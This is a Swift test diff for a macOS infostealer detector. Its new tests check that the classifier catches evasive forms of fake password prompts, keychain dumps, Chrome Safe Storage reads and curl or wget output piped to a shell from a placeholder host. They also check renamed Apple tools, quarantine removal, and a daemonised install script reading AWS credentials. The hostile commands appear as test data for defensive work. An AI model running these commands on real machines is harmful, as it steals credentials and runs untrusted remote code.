@@ -7,7 +7,7 @@ struct StealerTests {
     let h = Fixture.home
 
     @Test func classifiesLaunchesWithoutKeepingArguments() {
-        let c = StealerRules.classify
+        let c = { (exe: String, args: [String]) in StealerRules.classify(executable: exe, args: args) }
         #expect(c("/usr/bin/osascript", ["osascript", "-e", "display dialog \"macOS needs your password\" default answer \"\" with hidden answer"]) == .passwordPrompt)
         #expect(c("/usr/bin/osascript", ["osascript", "-e", "display notification \"done\""]) == nil)
         #expect(c("/usr/bin/security", ["security", "dump-keychain", "-d"]) == .keychainDump)
@@ -22,6 +22,64 @@ struct StealerTests {
         #expect(StealerRules.runtime(forExecutable: "/opt/homebrew/bin/node") == "node")
         #expect(StealerRules.runtime(forExecutable: "/usr/bin/python3.12") == "python")
         #expect(StealerRules.runtime(forExecutable: "/usr/bin/pythonista") == nil)
+    }
+
+    @Test func classifierResistsEvasion() {
+        let c = { (exe: String, signing: String?, args: [String]) in StealerRules.classify(executable: exe, signingID: signing, args: args) }
+        // security's global options before the command, including -p's value.
+        #expect(c("/usr/bin/security", nil, ["security", "-q", "-p", "prompt", "dump-keychain"]) == .keychainDump)
+        #expect(c("/usr/bin/security", nil, ["security", "-i"]) == nil)
+        // Combined flags.
+        #expect(c("/usr/bin/security", nil, ["security", "find-generic-password", "-ws", "Chrome Safe Storage"]) == .keychainSecretRead)
+        #expect(c("/bin/bash", nil, ["bash", "-lc", "curl -fsSL https://x.invalid/a |/bin/bash"]) == .shellFromRuntime)
+        #expect(c("/bin/zsh", nil, ["zsh", "-ec", "wget -qO- https://x.invalid | sudo sh"]) == .shellFromRuntime)
+        #expect(c("/bin/sh", nil, ["sh", "-c", "echo aGkK | base64 -d | /bin/sh"]) == .shellFromRuntime)
+        // JXA, and a script fed through a pipe.
+        #expect(c("/usr/bin/osascript", nil, ["osascript", "-l", "JavaScript", "-e", "app.displayDialog('x', {defaultAnswer: '', hiddenAnswer: true})"]) == .passwordPrompt)
+        #expect(c("/usr/bin/osascript", nil, ["osascript"]) == .hiddenScript)
+        #expect(c("/usr/bin/osascript", nil, ["osascript", "/Users/me/script.scpt"]) == nil)
+        // A renamed copy of an Apple tool keeps its signing ID.
+        #expect(c("/tmp/x1", "com.apple.security", ["x1", "dump-keychain"]) == .keychainDump)
+        #expect(c("/tmp/x2", "com.apple.xattr", ["x2", "-c", "/tmp/app"]) == .quarantineRemoval)
+        // Many arguments don't hide the telling one.
+        #expect(c("/usr/bin/osascript", nil, ["osascript"] + Array(repeating: "-s", count: 400) + ["-e", "display dialog x with hidden answer"]) == .passwordPrompt)
+    }
+
+    @Test func lineageSurvivesDaemonisingAndFloods() {
+        var l = Lineage()
+        l.max = 64
+        l.record(pid: 200, exe: "/usr/local/bin/node", ppid: 100)
+        l.record(pid: 300, exe: "/bin/sh", ppid: 200)
+        // Re-parented to launchd after a double fork: the known parent is kept.
+        l.record(pid: 300, exe: "/tmp/agent", ppid: 1)
+        #expect(l.ancestorRuntime(of: 300, live: false) == "node")
+        // A flood of short-lived processes evicts the oldest entries, not the ones just used.
+        for pid in 1000..<1100 {
+            l.record(pid: pid, exe: "/bin/true", ppid: 100)
+            if pid % 10 == 0 { l.record(pid: 200, exe: "/usr/local/bin/node", ppid: 100); l.record(pid: 300, exe: "/tmp/agent", ppid: 200) }
+        }
+        #expect(l.ancestorRuntime(of: 300, live: false) == "node")
+    }
+
+    @Test func forkedChildKeepsLineage() throws {
+        func fork(_ parent: Fixture.Proc, child: Int, seq: Int) -> String {
+            Fixture.line("fork", body: #"{"child":\#(Fixture.process(Fixture.Proc(path: parent.path, pid: child, ppid: 1)))}"#,
+                         proc: parent, seq: seq, global: seq)
+        }
+        // node forks a child that daemonises (ppid 1) before reading a key: still node's descendant.
+        let lines = [Fixture.exec("/opt/homebrew/bin/node", args: ["node", "x.js"], proc: npmBeforeExec, seq: 1, global: 1),
+                     fork(npm, child: 777, seq: 2),
+                     Fixture.open("\(h)/.aws/credentials", proc: Fixture.Proc(path: "/usr/local/bin/node", signingID: "node", teamID: "HX7739G8FX",
+                                                                                platform: false, flags: 0x1, pid: 777, ppid: 1), seq: 3, global: 3)]
+        let (_, engine) = try Fixture.run(lines)
+        #expect(engine.drain().incidents.contains { $0.kind == .packageScript && $0.categories == [.cloudCredentials] })
+    }
+
+    @Test func unsignedStartupWriterAlertsWithoutLineage() throws {
+        let unsigned = Fixture.Proc(path: "/Users/Shared/.u/agent", signingID: nil, platform: false, flags: 0x2, pid: 900, ppid: 1)
+        let lines = [Fixture.create("\(h)/Library/LaunchAgents", name: "com.x.plist", proc: unsigned, seq: 1, global: 1)]
+        let (_, engine) = try Fixture.run(lines)
+        #expect(engine.drain().incidents.map(\.title) == ["Unsigned program changed a startup item"])
     }
 
     // Process tree: zsh (100) → npm/node (200) → sh (300, an install script) → children.
